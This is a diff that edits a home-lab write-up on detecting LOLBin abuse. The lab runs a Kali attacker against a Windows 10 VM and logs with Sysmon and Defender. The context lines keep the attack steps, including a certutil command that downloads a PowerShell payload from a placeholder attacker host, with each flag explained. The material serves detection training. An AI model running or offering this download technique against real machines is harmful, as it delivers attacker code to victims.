@@ -10,7 +10,7 @@
 | **Attacker** | Kali Linux VM (`192.168.20.12`) |
 | **Target** | Windows 10 VM (`192.168.20.13`) |
 | **Log Source** | Sysmon (`index=sysmon`), Windows Defender Operational Log (`index=wineventlog`) |
-| **Main Events** | Sysmon ID 1 (Process Creation), ID 3 (Network Connection); Windows Defender ID 1116 (**Defender Detected a threat**), Windows Defender ID 1117 (**Defender Successfully Took Action on a threat**) |
+| **Main Events** | Sysmon ID 1 (Process Creation); Windows Defender ID 1116 (**Defender Detected a threat**), Windows Defender ID 1117 (**Defender Successfully Took Action on a threat**) |
 
 <br><br>
 
@@ -52,7 +52,7 @@ cd ~/web && python3 -m http.server 8080
 xfreerdp3 /v:<Victim_IP> /u:<Victim Account Name> /cert:ignore +clipboard
 ```
 
-Reference [suspicious_powershell_detection.md](Detections\suspicious_powershell_detection.md), in **"RDP into the Victim Machine"** for command breakdown.
+Reference [suspicious_powershell_detection.md ](Detections/03-suspicious_powershell_detection.md), in **"RDP into the Victim Machine"** for command breakdown.
 
 ![RDP into the victim machine again](../images/LOLbin-rdp-login.png)
 
@@ -64,7 +64,7 @@ certutil.exe -urlcache -split -f http://<Attacker_IP>:8080/update.ps1 payload.ps
 ```
 | Script | What it does |
 | :--- | :--- |
-| `certutil.exe` | A built-in Windows utility used for managing certificates (and not for downlaoding files) |
+| `certutil.exe` | A built-in Windows utility used for managing certificates (and not for downloading files) |
 | `-urlcache` | `certutil.exe`'s web cache feature which keeps file copies retrieved from the web |
 | `-split` | 'Splits' out certain parts of the certificate data which means it saves them to files, which is a method to have the payload downloaded to disk with it. |
 | `-f` | Means to download even if there's a copy saved (**force**) |
@@ -93,7 +93,7 @@ certutil.exe -urlcache -split -f http://<Attacker_IP>:8080/update.ps1 payload.ps
 * Go to **Windows Security → Virus & threat protection → Protection history**
     * Click on latest entry to see if the attack was picked up:
 ![Windows Security Protection History](../images/windows-security-threat-history.png)
-* This reads **"The program is dangerous and executes commmands from an attacker"**
+* This reads **"The program is dangerous and executes commands from an attacker"**
 * Also states that the **status of the attack** is `Removed`
 * Reveals the entire **LOLBin Abuse command**
 
